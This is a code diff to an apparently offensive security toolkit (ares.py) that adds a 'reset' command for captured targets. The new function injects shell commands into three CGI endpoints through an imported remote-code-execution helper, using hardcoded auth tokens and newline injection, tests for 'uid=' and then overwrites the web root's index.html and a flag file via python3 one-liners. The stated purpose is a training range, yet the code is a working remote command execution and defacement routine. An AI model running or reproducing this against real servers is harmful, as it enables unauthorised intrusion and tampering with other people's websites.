@@ -611,6 +611,40 @@ async def cmd_ctf(args):
     return result
 
 
+async def cmd_reset_target(args):
+    """Reset a captured target back to clean state."""
+    if not args:
+        print("  Usage: ares.py reset <target>")
+        return
+    target = args[0].replace("http://", "").replace("https://", "").rstrip("/")
+    import base64 as b64mod
+    from tools.red.web_exploit import execute_rce
+
+    html = '<!DOCTYPE html><html><head><title>ARES Training Range</title></head><body style="background:#080b14;color:#2ecc71;font-family:sans-serif;display:flex;align-items:center;justify-content:center;min-height:100vh"><div style="text-align:center;padding:40px;border:1px solid #1a2744;border-radius:12px;background:#0c1322;max-width:500px"><h1>ARES Training Range</h1><p style="color:#576574">Ready for capture</p><div style="margin-top:20px;padding:10px;border:1px solid #1a2744;border-radius:6px;color:#2ecc71;font-size:11px;letter-spacing:2px">STATUS: PROTECTED</div></div></body></html>'
+    b64 = b64mod.b64encode(html.encode()).decode()
+
+    reset_methods = [
+        lambda cmd: execute_rce(target, 80, '/cgi-bin/panel', 'action', cmd,
+                               extra_headers={"X-Auth-Token": "ares-target-key-2026"}),
+        lambda cmd: execute_rce(target, 80, '/cgi-bin/gateway', 'op', f"\n{cmd}",
+                               extra_params="module=admin&key=fw-40096b46"),
+        lambda cmd: execute_rce(target, 80, '/cgi-bin/svc', 'task', f"\n{cmd}",
+                               extra_params="fn=maintain&auth=L6-40096b-01"),
+    ]
+
+    for method in reset_methods:
+        try:
+            r = await method("id")
+            if "uid=" in str(r):
+                await method(f"python3 -c \"open('/var/www/html/index.html','wb').write(__import__('base64').b64decode('{b64}'))\"")
+                await method("python3 -c \"open('/var/www/html/flag.txt','w').write('NO FLAG PLANTED')\"")
+                print(f"  \033[92mReset complete\033[0m - http://{target}")
+                return
+        except Exception:
+            continue
+    print(f"  \033[91mCould not reset - no working RCE path found\033[0m")
+
+
 COMMANDS = {
     "resolve": cmd_resolve,
     "recon": cmd_recon,
@@ -636,6 +670,7 @@ COMMANDS = {
     "sqli": cmd_sqli,
     "zeroday": cmd_zeroday,
     "exploitdb": cmd_exploitdb,
+    "reset": cmd_reset_target,
 }
 
 
